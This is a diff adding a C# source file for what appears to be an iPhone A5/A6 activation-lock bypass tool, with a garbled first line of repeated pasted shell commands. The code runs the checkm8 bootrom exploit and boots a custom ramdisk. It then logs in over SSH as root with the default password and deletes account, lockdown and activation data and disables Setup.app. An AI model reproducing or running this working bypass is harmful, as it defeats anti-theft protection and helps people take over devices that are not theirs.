@@ -1,0 +1,247 @@
+nano ~/A5A6Bypasser-Linux/Services/BypassEngine.csnano ~/A5A6Bypasser-Linux/Services/BypassEngine.csnano ~/A5A6Bypasser-Linux/Services/BypassEngine.csnano ~/A5A6Bypasser-Linux/Services/BypassEngine.csnano ~/A5A6Bypasser-Linux/Services/BypassEngine.csusing System.Diagnostics;
+using System.IO;
+using System.Net.Sockets;
+using System.Threading.Tasks;
+
+namespace A5A6Bypasser.Services;
+
+public record ProgressEvent(double Percent, string Message);
+
+public class BypassEngine
+{
+    public event Action<ProgressEvent>? ProgressChanged;
+    private void Emit(double pct, string msg) => ProgressChanged?.Invoke(new(pct, msg));
+
+    private static string Tool(string n) =>
+        Path.Combine(AppDomain.CurrentDomain.BaseDirectory, "tools", n);
+
+    private static string? FindFile(params string[] names)
+    {
+        foreach (var n in names)
+        {
+            var p = Tool(n);
+            if (File.Exists(p)) return p;
+        }
+        return null;
+    }
+
+    public async Task RunAsync(DeviceInfo dev)
+    {
+        Emit(3, "Checking tools…");
+        EnsureFiles("iBSS.n42.RELEASE.dfu", "iBEC.n42.RELEASE.dfu",
+                    "DeviceTree.n42ap.img3", "kernelcache.release.n42");
+        var ramdisk = FindFile("ramdisk.dmg", "058-49199-036.dmg")
+            ?? throw new FileNotFoundException("ramdisk.dmg not found in tools/");
+
+        Emit(8, "Waiting for DFU…");
+        await WaitForDfu(120_000);
+
+        Emit(22, "Running checkm8 exploit…");
+        await RunExploit();
+
+        Emit(28, "Waiting for pwnDFU…");
+        await WaitForPwnDfu(40_000);
+
+        Emit(35, "Sending iBSS…");
+        await RunWithRetry("irecovery", $"-f \"{Tool("iBSS.n42.RELEASE.dfu")}\"", 10);
+        Emit(42, "Sending iBEC…");
+        await RunWithRetry("irecovery", $"-f \"{Tool("iBEC.n42.RELEASE.dfu")}\"", 10);
+        Emit(48, "Sending DeviceTree…");
+        await RunWithRetry("irecovery", $"-f \"{Tool("DeviceTree.n42ap.img3")}\"", 10);
+        Emit(54, "Sending kernelcache…");
+        await RunWithRetry("irecovery", $"-f \"{Tool("kernelcache.release.n42")}\"", 10);
+        Emit(60, "Sending ramdisk…");
+        await RunWithRetry("irecovery", $"-f \"{ramdisk}\"", 10);
+        Emit(66, "Booting ramdisk (bootx)…");
+        await RunWithRetry("irecovery", "-c bootx", 5);
+
+        Emit(72, "Starting iproxy 2222 -> 6414…");
+        var proxy = Process.Start(new ProcessStartInfo
+        {
+            FileName = "iproxy",
+            Arguments = "2222 6414",
+            UseShellExecute = false,
+            CreateNoWindow = true,
+            RedirectStandardOutput = true,
+            RedirectStandardError = true
+        })!;
+
+        try
+        {
+            Emit(78, "Waiting for SSH 127.0.0.1:2222…");
+            await WaitForTcp("127.0.0.1", 2222, 90_000);
+
+            Emit(82, "Connecting via SSH…");
+            await RunSshCommands();
+
+            Emit(100, "Bypass complete");
+        }
+        finally
+        {
+            try { if (!proxy.HasExited) proxy.Kill(); } catch { }
+        }
+    }
+
+    private static async Task RunSshCommands()
+    {
+        var script = string.Join("; ",
+            "mount.sh 2>/dev/null || true",
+            "rm -rf /mnt2/mobile/Library/Preferences/*.plist",
+            "rm -rf /mnt2/root/Library/Caches/*",
+            "rm -rf /mnt2/db/lockdown/*",
+            "rm -rf /mnt2/mobile/Library/Accounts/*",
+            "rm -f /mnt2/mobile/Library/Preferences/com.apple.accountsd.plist",
+            "rm -f /mnt2/mobile/Library/Preferences/com.apple.AppStore.plist",
+            "rm -f /mnt2/mobile/Library/Preferences/com.apple.mobileact*.plist",
+            "rm -f /mnt2/mobile/Library/Preferences/com.apple.commcenter.plist",
+            "if [ -d /mnt1/Applications/Setup.app ]; then mv /mnt1/Applications/Setup.app /mnt1/Applications/Setup.app.bak; fi",
+            "uicache 2>/dev/null || true",
+            "sync; reboot_bak"
+        );
+
+        Exception? last = null;
+        for (int i = 1; i <= 15; i++)
+        {
+            try
+            {
+                var psi = new ProcessStartInfo
+                {
+                    FileName = "sshpass",
+                    Arguments = "-p alpine ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null " +
+                                "-oHostKeyAlgorithms=+ssh-rsa,ssh-dss " +
+                                "-oKexAlgorithms=+diffie-hellman-group1-sha1,diffie-hellman-group14-sha1 " +
+                                "-oPubkeyAcceptedAlgorithms=+ssh-rsa,ssh-dss " +
+                                "-oCiphers=+aes128-cbc,3des-cbc,aes256-cbc " +
+                                "-oMACs=+hmac-sha1,hmac-md5 " +
+                                $"-p 2222 root@127.0.0.1 \"{script}\"",
+                    UseShellExecute = false,
+                    CreateNoWindow = true,
+                    RedirectStandardOutput = true,
+                    RedirectStandardError = true
+                };
+                using var p = Process.Start(psi)!;
+                var err = await p.StandardError.ReadToEndAsync();
+                await p.WaitForExitAsync();
+                if (p.ExitCode == 0) return;
+                last = new Exception($"sshpass exit {p.ExitCode}: {err}");
+            }
+            catch (Exception ex) { last = ex; }
+            await Task.Delay(2000);
+        }
+        throw new Exception($"SSH failed: {last?.Message}");
+    }
+
+    private static void EnsureFiles(params string[] names)
+    {
+        foreach (var n in names)
+            if (!File.Exists(Tool(n)))
+                throw new FileNotFoundException($"Missing tools/{n}");
+    }
+
+    private static async Task RunExploit()
+    {
+        var sh = Tool("exploit.sh");
+        if (File.Exists(sh)) { await Run("bash", sh, 180_000); return; }
+        var ipwndfu = Tool("ipwndfu");
+        if (File.Exists(ipwndfu)) { await Run("python3", $"{ipwndfu} -p", 180_000); return; }
+        foreach (var name in new[] { "king", "gaster", "checkm8_a6" })
+        {
+            var bin = Tool(name);
+            if (File.Exists(bin)) { await Run(bin, "", 180_000); return; }
+        }
+        throw new Exception("Exploit not found in tools/");
+    }
+
+    private static async Task Run(string exe, string args, int timeoutMs = 60_000)
+    {
+        var path = exe.StartsWith("/") ? exe : (File.Exists(Tool(exe)) ? Tool(exe) : exe);
+        using var p = Process.Start(new ProcessStartInfo
+        {
+            FileName = path, Arguments = args,
+            UseShellExecute = false, RedirectStandardOutput = true,
+            RedirectStandardError = true, CreateNoWindow = true,
+            WorkingDirectory = Path.Combine(AppDomain.CurrentDomain.BaseDirectory, "tools")
+        })!;
+        var errTask = p.StandardError.ReadToEndAsync();
+        if (!p.WaitForExit(timeoutMs)) { try { p.Kill(true); } catch { } throw new TimeoutException($"{exe} timeout"); }
+        var err = await errTask;
+        if (p.ExitCode != 0) throw new Exception($"{exe} exit {p.ExitCode}: {err}");
+    }
+
+    private static async Task RunWithRetry(string exe, string args, int maxAttempts)
+    {
+        Exception? last = null;
+        for (int i = 1; i <= maxAttempts; i++)
+        {
+            try { await Run(exe, args, 60_000); return; }
+            catch (Exception ex) { last = ex; await Task.Delay(1500); }
+        }
+        throw new Exception($"{exe} failed after {maxAttempts} attempts: {last?.Message}");
+    }
+
+    private static async Task WaitForDfu(int timeoutMs)
+    {
+        var deadline = Environment.TickCount + timeoutMs;
+        while (Environment.TickCount < deadline)
+        {
+            try
+            {
+                using var p = Process.Start(new ProcessStartInfo
+                {
+                    FileName = File.Exists(Tool("irecovery")) ? Tool("irecovery") : "irecovery",
+                    Arguments = "-q",
+                    UseShellExecute = false, RedirectStandardOutput = true,
+                    RedirectStandardError = true, CreateNoWindow = true
+                })!;
+                var output = await p.StandardOutput.ReadToEndAsync();
+                await p.WaitForExitAsync();
+                if (output.Contains("ECID") || output.Contains("CPID")) return;
+            }
+            catch { }
+            await Task.Delay(1500);
+        }
+        throw new TimeoutException("DFU device not found");
+    }
+
+    private static async Task WaitForPwnDfu(int timeoutMs)
+    {
+        var deadline = Environment.TickCount + timeoutMs;
+        while (Environment.TickCount < deadline)
+        {
+            try
+            {
+                using var p = Process.Start(new ProcessStartInfo
+                {
+                    FileName = File.Exists(Tool("irecovery")) ? Tool("irecovery") : "irecovery",
+                    Arguments = "-q",
+                    UseShellExecute = false, RedirectStandardOutput = true,
+                    RedirectStandardError = true, CreateNoWindow = true
+                })!;
+                var output = await p.StandardOutput.ReadToEndAsync();
+                await p.WaitForExitAsync();
+                if (output.Contains("CPID") && (output.Contains("PWND") || output.Contains("pwn")))
+                    return;
+            }
+            catch { }
+            await Task.Delay(1000);
+        }
+        throw new TimeoutException("pwnDFU not reached");
+    }
+
+    private static async Task WaitForTcp(string host, int port, int timeoutMs)
+    {
+        var deadline = Environment.TickCount + timeoutMs;
+        while (Environment.TickCount < deadline)
+        {
+            try
+            {
+                using var tcp = new TcpClient();
+                await tcp.ConnectAsync(host, port);
+                if (tcp.Connected) return;
+            }
+            catch { }
+            await Task.Delay(1500);
+        }
+        throw new TimeoutException($"SSH port {port} did not open");
+    }
+}
